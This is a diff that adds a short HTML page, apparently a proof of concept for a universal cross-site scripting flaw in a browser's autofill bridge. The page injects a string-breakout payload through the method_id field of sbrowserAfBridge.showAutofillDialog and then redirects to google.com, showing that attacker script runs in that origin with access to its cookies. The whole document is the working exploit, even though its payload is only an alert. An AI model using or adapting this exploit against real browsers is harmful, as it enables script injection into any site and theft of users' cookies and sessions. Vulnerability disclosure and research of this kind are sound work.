@@ -1,0 +1,6 @@
+<!DOCTYPE html><html><head><title>Noticky</title><meta charset="utf-8"></head><body>
+<script>
+var POISON = 'x"),alert("UXSS PROOF: attacker-controlled JavaScript is executing in "+location.origin+" - cookies readable: "+(document.cookie.length>0)),("';
+sbrowserAfBridge.showAutofillDialog(JSON.stringify({method_id: POISON, flavor: "email", query: ""}));
+setTimeout(function(){ location.href = "https://www.google.com/"; }, 800);
+</script></body></html>
